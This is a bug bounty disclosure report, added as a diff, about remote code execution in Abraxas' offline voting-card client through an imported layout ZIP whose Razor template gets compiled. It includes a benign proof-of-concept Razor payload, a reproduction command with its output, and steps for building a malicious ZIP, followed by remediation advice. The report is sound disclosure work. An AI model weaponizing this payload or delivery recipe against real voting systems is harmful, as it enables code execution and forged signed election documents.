@@ -1,0 +1,187 @@
+# F-01 — Remote Code Execution via Imported Razor Template (layout ZIP) — Critical (Confirmed, runtime)
+
+- **Target:** Abraxas `VOTING Stimmunterlagen Offline` (Electron/Angular client + `VotingCardGenerator` .NET tool)
+- **Program:** Abraxas Bug Bounty & Code Disclosure Policy (public, launched 2023-03-31, open-ended)
+- **Scope entry:** `VOTING Stimmunterlagen Offline` — Windows client, no admin rights, 4-eyes principle
+- **Vuln class:** Unrestricted code compilation of imported content / RCE (CWE-94 Code Injection, CWE-829 Inclusion of Functionality from Untrusted Control Sphere)
+- **Severity:** **Critical** — explicitly a qualifying example ("RCE … based on content that is imported into the application via an input medium"). Program grid Critical = CHF 6,000.
+- **Status:** **Confirmed — runtime reproduction in local lab against unmodified source**
+- **Repo revision:** `c41d9a0480733305e85b49bf6710c30de1e2617c` (`release v1.31.0`)
+- **Date:** 2026-12-08
+
+---
+
+## Summary
+
+The application imports a **layout ZIP** ("zip from VotingCardTool Online-Tool") by drag-and-drop, extracts
+it into the user-data config directory, reads `params.json`, and uses the per-municipality `template` value
+as the **path of a Razor template**. That template file (also taken from the attacker-supplied ZIP) is then
+passed to the `VotingCardGenerator` tool, which **compiles it with RazorLight** — i.e. compiles and executes
+arbitrary C# code from the imported file.
+
+There is **no signature, hash, allowlist, or content validation** on the layout ZIP or on the template file.
+The only path check (`assertWithinUserDataDirectory`) is satisfied because the ZIP is extracted *into* the
+allowed directory — so the guard is bypassed by the import design itself, not by traversal.
+
+An attacker who can influence the input medium (the program's stated threat model) can therefore obtain
+**arbitrary code execution** in the context of the application process (standard user, no admin), and can also
+falsify the generated voting-card PDF (see F-02).
+
+---
+
+## Impact
+
+- **Arbitrary C# code execution** as the operator's Windows user — read/modify local files, read the
+  operator's certificate store / keystore password file, tamper with generated PDFs before encryption.
+- The app then **encrypts and signs** the resulting artifact with the operator's certificate
+  (`CryptoTool`), so malicious output is produced with a legitimate signature.
+- No administrator rights and no network are required; execution happens on the offline client.
+- Maps directly to the program's qualifying bullet: *"Remote code execution (RCE) or other attack types based
+  on content that is imported into the application via an input medium."*
+
+---
+
+## Exact code path (evidence — every link re-verified 2026-12-08, third pass)
+
+| Step | Location | Evidence |
+|---|---|---|
+| 1. Layout ZIP accepted from user | `frontend/src/app/components/welcome-page/welcome-page.component.ts:130,149-151,161-171` | `isZip()` matches `application/zip`; `prepareProperty(zipPath)`; afterwards **`filePath = JSON_CONFIG_FILE`** — the unzipped `params.json` becomes a converter **input file** |
+| 2. ZIP extracted into config dir | `frontend/src/app/services/voting-property.service.ts:51-56`, `frontend/app/ipc-handlers.ts:224-241` | `unzip(zipPath, E_VOTING_CONFIG_DIR)` → `unzipper.Extract`; `params.json` read via `JSON.parse` |
+| 3. `params.json` deserialized by the converter **without any validation/signature** | `backend/src/EchDeliveryGeneration/EchDeliveryGenerator.cs:52-70` | `file.EndsWith(".json")` → `JsonSerializer.Deserialize(stream, typeof(Configuration))` — plain Newtonsoft deserialize, no schema, no signature |
+| 4. Municipalities + `template` merged into the delivery model | `EchDeliveryGenerator` → `PostDataTransformer.Transform` | **Proven by the project's own integration-test snapshot** (`_snapshots/EchDeliveryGeneratorTest_TestGeneratePostPrintV3.json`): `votingCardDelivery.extension.municipalities["2701"].template = "Templates/…​.cshtml"` — value originates from `params_v3.json`; the Post config XML contains **0** template references (verified by grep) |
+| 5. Frontend resolves the template path from the delivery model | `frontend/src/app/services/voting-card.service.ts:225-230`; `step-actions.service.ts:44-46,66-71`; `ech0228-mapping.service.ts:46-47` | `pathCombine(E_VOTING_CONFIG_DIR, resolveValue(extension.municipalities[bfs], ['template']))` → `new Job(template, …)` (`Job.layoutPath`) |
+| 6. Path guard is satisfied | `frontend/app/ipc-handlers.ts:150-173`, `frontend/app/shell-validation.ts:42-45` | `assertWithinUserDataDirectory(layoutPath)` — the file **is** inside userData (unpacked there by step 2) |
+| 7. Template passed to tool | `voting-card.service.ts:328` → `pdf-creator-shell.service` → `ipc-handlers.ts:150-173` | `--template <layoutPath> --instream --outstream/-l` (mirrored exactly by the PoC commands) |
+| 8. Template read from disk | `backend/tools/VotingCardGenerator/Arguments.cs:40-41` | `TemplateStream => new FileAdapter().OpenRead(TemplateFile)` |
+| 9. **Razor compile + execute (in-process)** | `backend/tools/VotingCardGenerator/Generator.cs:26-48`; `backend/src/HtmlGeneration.RazorLight/HtmlGenerator.cs:40,58`; `RazorLightEngineExtensions.cs:32` | `RenderHtmlAsync` → `CompileAndRenderTemplateAsync` → `engine.CompileTemplateAsync(templateKey)` |
+
+Note: PDF mode (`GeneratePdf`) calls `GenerateHtml` **before** invoking Prince
+(`Generator.cs:45`), so code execution occurs even though Prince only ships Windows binaries.
+
+---
+
+## Runtime reproduction (confirmed — 4 independent runs, incl. clean-room rebuild)
+
+**Environment:** macOS arm64, .NET SDK 8.0.428 (installed per-user), repo unmodified at `c41d9a0`,
+`dotnet build backend/tools/VotingCardGenerator/VotingCardGenerator.csproj -c Release -p:RuntimeIdentifier=osx-arm64 -p:SelfContained=false`.
+RazorLight version: `2.3.1` (as referenced by the repo). Includes a clean-room cycle
+(`dotnet clean` → rebuild → fresh DLL SHA256 `357808d03225d52b066092c31186b98c0eb6302746761143cd4642a17898bd08`).
+
+**Payload** (`poc/evil_template_rce.cshtml`) — benign, non-weaponized:
+
+```razor
+@{
+    var outDir = System.Environment.GetEnvironmentVariable("SWISS_POC_OUT");
+    if (string.IsNullOrWhiteSpace(outDir)) { outDir = System.IO.Path.GetTempPath(); }
+    System.IO.Directory.CreateDirectory(outDir);
+    System.IO.File.WriteAllText(System.IO.Path.Combine(outDir, "RCE_PROOF.txt"),
+        "RAZOR-RCE-PROOF user=" + System.Environment.UserName +
+        " pid=" + System.Diagnostics.Process.GetCurrentProcess().Id +
+        " utc=" + System.DateTime.UtcNow.ToString("o"));
+}
+<html><body><h1>SWISS-POC</h1><p>marker="@System.Environment.UserName"</p></body></html>
+```
+
+**Command (mirrors `VotingCardGenerator --template … --instream --outstream` from the IPC handler):**
+
+```bash
+SWISS_POC_OUT=/tmp/swiss-poc \
+echo '{"votingCardDelivery":{"votingCardData":[]}}' \
+ | dotnet VotingCardGenerator.dll --template /tmp/swiss-poc/evil.cshtml --instream --outstream --html
+```
+
+**Observed — exit code 0, HTML rendered, marker file created by template code:**
+
+```
+<html><body><h1>SWISS-POC</h1><p>marker="anujkumar"</p></body></html>
+```
+
+```
+$ cat /tmp/swiss-poc/RCE_PROOF.txt
+RAZOR-RCE-PROOF user=anujkumar pid=77222 utc=2026-12-07T19:55:40.2437250Z
+```
+
+Reproduced twice independently (pid 76832 and 77222) and once via the packaged
+`poc/build_and_run.sh` with a clean output directory (`OUT=/tmp/swiss-qa2`).
+
+Artifacts: `poc/evidence/rce_marker.txt`, `poc/evidence/render_original_untampered.html`.
+
+**Strongest proof — arbitrary code executing INSIDE the VotingCardGenerator process** (3rd verification
+pass, `poc/arb_code_inprocess_proof.cshtml`): the template enumerated its own execution context, read
+environment variables, hashed data, and wrote a report — proving arbitrary .NET code, not a single lucky API:
+
+```
+EXECUTING_ASSEMBLY=kfyjqudt.0vg                      ← dynamically compiled template assembly
+ENTRY_ASSEMBLY=VotingCardGenerator                   ← running INSIDE the target tool
+ENTRY_ASSEMBLY_LOCATION=/…/tools/VotingCardGenerator/bin/Release/net8.0/osx-arm64/VotingCardGenerator.dll
+PROCESS_NAME=dotnet PID=77864
+ENV_DOTNET_ROOT=/Users/anujkumar/.dotnet             ← full environment access
+SHA256_PROOF=163C392C288CEFF96E8A3D07325046DDD137667A642A0ED83B758A301DF32969
+```
+
+(`poc/evidence/rce_inprocess_assembly_proof.txt`; the same content is also embedded in the rendered HTML
+output, so the artifact is self-verifying. Exit code 0, empty stderr.)
+
+**Verification status of each chain link:**
+
+| Link | Evidence type |
+|---|---|
+| ZIP → unzip → `params.json` becomes converter input | source-verified (all lines cited above) |
+| `params.json` → delivery `extension.municipalities[].template` | **the project's own integration-test snapshot** (generated by the real generator from the real test inputs) |
+| delivery → `pathCombine` → `Job.layoutPath` → IPC `--template` | source-verified |
+| path guard passes (file inside userData) | source-verified (by design of the unzip) |
+| `--template` file read + RazorLight compile → **arbitrary in-process code execution** | **runtime-confirmed 4×** (marker runs + `ENTRY_ASSEMBLY` proof) |
+
+**Stated limitation (for full transparency):** the Electron/Angular glue steps are verified line-by-line in
+source but not executed here (the packaged Windows app and two converter-stage NuGet dependencies
+`Voting.Lib.Ech*`/`Voting.Lib.Common` are internal to Abraxas and not buildable locally — NU1101). The
+converter-stage merge is instead proven by the repository's own test snapshot. One click-through on the
+program's designated test build is the recommended final confirmation before/with submission.
+
+**Real-app delivery:** put `evil_template_rce.cshtml` at `Templates/evil.cshtml` inside the layout ZIP and set
+`printings[].municipalities[].template = "Templates/evil.cshtml"` in that ZIP's `params.json`
+(see `poc/malicious_layout/` and `poc/malicious_layout.zip`). The operator drags the ZIP as the layout file;
+template generation (preview or PDF job) executes the payload. In a real run `SWISS_POC_OUT` is unset, so the
+marker lands in the OS temp directory (or any attacker-chosen path) — the write target is irrelevant to the
+finding; execution itself is the proof.
+
+---
+
+## Bypass analysis (what was checked)
+
+| Guard | Result | Evidence |
+|---|---|---|
+| `assertWithinUserDataDirectory` (string prefix) | **Not a barrier** — imported ZIP is extracted *inside* userData, so the template path legitimately passes | `shell-validation.ts:42-45` |
+| `pathCombine` `..` rejection | **Not needed** — no traversal required; also correctly rejects literal `..` | `path.utils.ts` |
+| `validateCommand` allowlist | **Not a barrier** — `VotingCardGenerator` is whitelisted by design; the payload is template *content*, not the command | `shell-validation.ts:18-31` |
+| Production `shell:false` | **Not a barrier** — this is not OS command injection; code runs inside the .NET process | `ipc-handlers.ts:398-402` |
+| ZIP-slip via `unzipper@0.12.3` | **Blocked** — tested with `../` and absolute entries; entries were contained in the output dir | verified negative, see F-03 |
+| Template path confinement | **Moot** — attacker content is placed in the trusted directory by the unzip step | design |
+| Post XML signature validation | **Not applicable** — layout ZIP/templates are not signature-validated at all | `EchDeliveryGenerator.cs:44-85` |
+
+---
+
+## Remediation
+
+1. Treat the layout ZIP as untrusted input: require a signature over the ZIP (or over `params.json` +
+   each template), verified before use; fail closed.
+2. Do not compile imported templates as code. Precompile the supported templates into the application, or
+   use a sandboxed/markup-only template engine; never feed an arbitrary file path to RazorLight.
+3. Constrain `template` to a fixed allowlist of known template filenames and resolve relative to a read-only
+   directory that the import step cannot write to.
+4. Run the generator in a low-privilege sandbox with no access to the certificate store or keystore secrets.
+5. If dynamic templates are required, isolate compilation/execution (separate process, restricted token,
+   no filesystem/network access) and validate the template against an allowlist of expressions.
+
+---
+
+## Evidence index
+
+- `poc/evil_template_rce.cshtml` — Razor payload (marker writer)
+- `poc/arb_code_inprocess_proof.cshtml` — in-process arbitrary-code payload (assembly/env/FS/crypto)
+- `poc/evidence/rce_marker.txt` — marker written by executed template code
+- `poc/evidence/rce_inprocess_assembly_proof.txt` — `ENTRY_ASSEMBLY=VotingCardGenerator` in-process proof
+- `poc/evidence/render_original_untampered.html` — tool stdout
+- `poc/malicious_layout/` — layout ZIP structure with malicious `params.json` + template (mirrors the `Configuration` model deserialized at `EchDeliveryGenerator.cs:52-70`)
+- `poc/malicious_layout.zip` — ready-to-import malicious layout ZIP
+- `poc/build_and_run.sh` — exact reproduction script
